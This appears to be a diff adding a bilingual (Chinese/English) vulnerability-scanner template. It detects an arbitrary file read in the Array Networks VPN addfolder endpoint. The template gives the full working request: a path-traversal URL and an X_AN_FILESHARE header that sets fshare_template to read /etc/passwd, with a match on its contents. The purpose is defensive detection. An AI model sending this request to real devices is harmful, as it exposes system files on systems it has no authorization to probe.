@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-arrayvpn-addfolder-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/prx/000/http/localhost/client_sec/%00../../../addfolder'
+    Headers: 'X_AN_FILESHARE: uname=t; password=t; sp_uname=t; flags=c3248;fshare_template=../../../../../../../../etc/passwd'
+    PostData: ''
+    AdditionalParams: ''
+    Remark: X_AN_FILESHARE 头的 fshare_template 参数未过滤，读取 /etc/passwd
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: Array VPN
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Array VPN addfolder 任意文件读取
+    Description: |
+      Array Networks VPN（AG 系列）文件共享模块 /prx/000/http/localhost/client_sec/%00../../../addfolder
+      处理 X_AN_FILESHARE 请求头时，fshare_template 参数未做路径校验，可目录穿越读取任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，误报率低。
+      已知边界：仅适用 Linux 部署的 AG 系列设备。
+    Solution: |
+      升级 Array VPN 固件；对 fshare_template 做路径规范化与白名单校验。
+  en:
+    Name: Array VPN addfolder Arbitrary File Read
+    Description: |
+      The file share module of Array Networks VPN (AG series) at
+      /prx/000/http/localhost/client_sec/%00../../../addfolder trusts the fshare_template value of
+      the X_AN_FILESHARE header without path validation, enabling traversal file reads.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response,
+      keeping false positives low.
+      Known limits: applies to Linux-based AG series devices.
+    Solution: |
+      Upgrade Array VPN firmware; normalize and whitelist fshare_template.
